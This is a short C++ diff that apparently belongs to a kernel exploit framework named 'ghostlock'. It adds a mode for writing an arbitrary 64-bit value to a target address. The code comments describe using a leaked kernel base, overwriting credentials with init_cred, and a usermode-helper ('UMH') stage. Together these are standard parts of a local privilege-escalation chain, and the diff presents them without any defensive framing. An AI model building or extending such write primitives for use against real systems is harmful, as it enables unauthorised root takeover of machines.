@@ -17,17 +17,27 @@ namespace ghostlock::memory {
         Disabled = 0,
         Zero = 1,
         Credential = 2,
+        /* An explicit 64-bit value, supplied at runtime. The page-derived and
+         * init_cred values cannot express a carrier link (a page VA computed
+         * from the leaked base), so the UMH stage needs this third source. */
+        Value = 3,
     };
 
     struct WriteRequest final {
         std::uintptr_t target = 0;
         WriteMode mode = WriteMode::Disabled;
         bool preserve_child = false;
+        std::uintptr_t value = 0;
 
         [[nodiscard]] static constexpr WriteRequest make(std::uintptr_t target,
                                                          WriteMode mode,
                                                          bool leaf) noexcept {
             return WriteRequest{target, mode, !leaf};
+        }
+
+        [[nodiscard]] static constexpr WriteRequest make_value(
+            std::uintptr_t target, std::uintptr_t value) noexcept {
+            return WriteRequest{target, WriteMode::Value, true, value};
         }
     };
 
